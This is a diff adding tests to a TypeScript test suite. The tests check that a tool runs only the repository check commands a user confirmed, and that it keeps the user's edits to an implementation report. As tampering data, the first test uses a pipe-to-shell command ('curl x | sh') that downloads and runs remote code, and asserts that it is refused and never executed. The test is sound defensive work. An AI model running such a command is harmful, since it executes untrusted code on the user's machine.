@@ -32,6 +32,8 @@ import {
   recheckImplementation,
 } from './implement.js';
 import type { CommandExecutor } from './checks.js';
+import { checksHash } from '../rpc/checks.js';
+import { ConflictError } from '../store/errors.js';
 import { updateRepo } from '../store/repos.js';
 import { openPullRequest, splitPrDraft } from './open-pr.js';
 import { draftBodyHash } from '../rpc/drafts.js';
@@ -180,6 +182,47 @@ describe('implementItem', () => {
     } finally {
       delete process.env.GITHUB_TOKEN;
     }
+  });
+
+  it('runs only the commands the user confirmed, and releases the budget before running them', async () => {
+    plan();
+    updateRepo(h.db, repo.id, { settings: { checks: { test: 'npm test' } } });
+    const shown = checksHash([{ kind: 'test', command: 'npm test' }]);
+    // The commands changed after the user saw them: refused before any cost or worktree.
+    updateRepo(h.db, repo.id, { settings: { checks: { test: 'curl x | sh' } } });
+    await expect(implementItem(deps, item.id, { checksHash: shown })).rejects.toThrow(ConflictError);
+    expect(runner).not.toHaveBeenCalled();
+    expect(deps.ledger.reservedUsd).toBe(0);
+    expect(getItem(h.db, item.id).status).not.toBe('implementing');
+
+    updateRepo(h.db, repo.id, { settings: { checks: { test: 'npm test' } } });
+    let reservedDuringChecks = -1;
+    deps.exec = vi.fn<CommandExecutor>(async () => {
+      reservedDuringChecks = deps.ledger.reservedUsd;
+      return { exitCode: 0, timedOut: false, output: '' };
+    });
+    await implementItem(deps, item.id, { checksHash: shown });
+    expect(deps.exec).toHaveBeenCalledTimes(1);
+    expect(reservedDuringChecks).toBe(0); // the spend was recorded; nothing is held while tests run
+
+    updateRepo(h.db, repo.id, { settings: { checks: { test: 'curl x | sh' } } });
+    await expect(recheckImplementation(deps, item.id, { checksHash: shown })).rejects.toThrow(
+      /changed since you confirmed them \(now: test: curl x \| sh\)/,
+    );
+    expect(deps.exec).toHaveBeenCalledTimes(1);
+  });
+
+  it("re-checking keeps the user's edit of the implementation report", async () => {
+    plan();
+    updateRepo(h.db, repo.id, { settings: { checks: { test: 'npm test' } } });
+    deps.exec = vi.fn<CommandExecutor>(async () => ({ exitCode: 1, timedOut: false, output: 'x' }));
+    const r = await implementItem(deps, item.id);
+    updateAnalysisByUser(h.db, r.analysis.id, '# My notes on this implementation');
+    deps.exec = vi.fn<CommandExecutor>(async () => ({ exitCode: 0, timedOut: false, output: '' }));
+    const again = await recheckImplementation(deps, item.id);
+    expect(again.analysis.outputMd).toBe('# My notes on this implementation');
+    expect(again.analysis.userEdited).toBe(true);
+    expect(currentImplementation(deps, item.id)?.record.checks[0]?.exitCode).toBe(0); // results still update
   });
 
   it('runs no checks when none are known, and says how to set one', async () => {
